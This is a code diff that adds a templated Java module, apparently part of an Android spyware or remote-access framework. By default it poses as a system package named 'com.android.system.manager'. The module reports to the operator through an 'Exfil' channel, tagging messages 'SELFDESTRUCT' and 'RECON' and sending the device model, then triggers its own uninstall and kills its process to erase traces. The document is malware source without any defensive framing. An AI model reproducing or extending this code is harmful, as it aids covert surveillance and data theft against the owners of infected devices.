@@ -1,0 +1,21 @@
+package {{ config.android.package | default('com.android.system.manager') }}.modules;
+
+import android.content.*;
+import android.net.Uri;
+import {{ config.android.package | default('com.android.system.manager') }}.Exfil;
+
+public class SelfdestructModule {
+    public static void now(Context ctx) {
+        Exfil.send("SELFDESTRUCT", "self-destruct initiated on " + android.os.Build.MODEL);
+        try { Thread.sleep(500); } catch (Exception ignored) {}
+        try {
+            Intent i = new Intent(Intent.ACTION_DELETE,
+                Uri.parse("package:" + ctx.getPackageName()));
+            i.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK);
+            ctx.startActivity(i);
+        } catch (Exception e) {
+            Exfil.send("RECON", "SELFDESTRUCT: uninstall intent failed: " + e.getMessage());
+        }
+        android.os.Process.killProcess(android.os.Process.myPid());
+    }
+}
